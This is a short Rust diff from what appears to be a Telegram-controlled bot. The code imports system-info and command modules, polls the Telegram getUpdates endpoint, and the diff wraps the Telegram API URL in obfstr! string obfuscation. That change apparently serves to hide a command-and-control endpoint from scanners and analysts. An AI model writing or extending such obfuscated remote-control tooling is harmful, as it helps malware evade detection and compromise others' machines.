@@ -8,13 +8,14 @@ use serde_json::Value;
 use std::time::Duration;
 use crate::sysinfo::get_system_info;
 use crate::commands::sys;
+use obfstr::obfstr;
 
 pub fn poll_bot() {
     let client = Client::builder()
         .timeout(Duration::from_secs(15))
         .build()
         .unwrap();
-    let url = format!("https://api.telegram.org/bot{}/getUpdates", crate::config::bot_token());
+    let url = obfstr!("https://api.telegram.org/bot").to_string() + &crate::config::bot_token() + obfstr!("/getUpdates");
 
     // BUGFIX: skip all pending updates on startup — offset=-1 returns only latest
     let _ = client.get(&url).query(&[
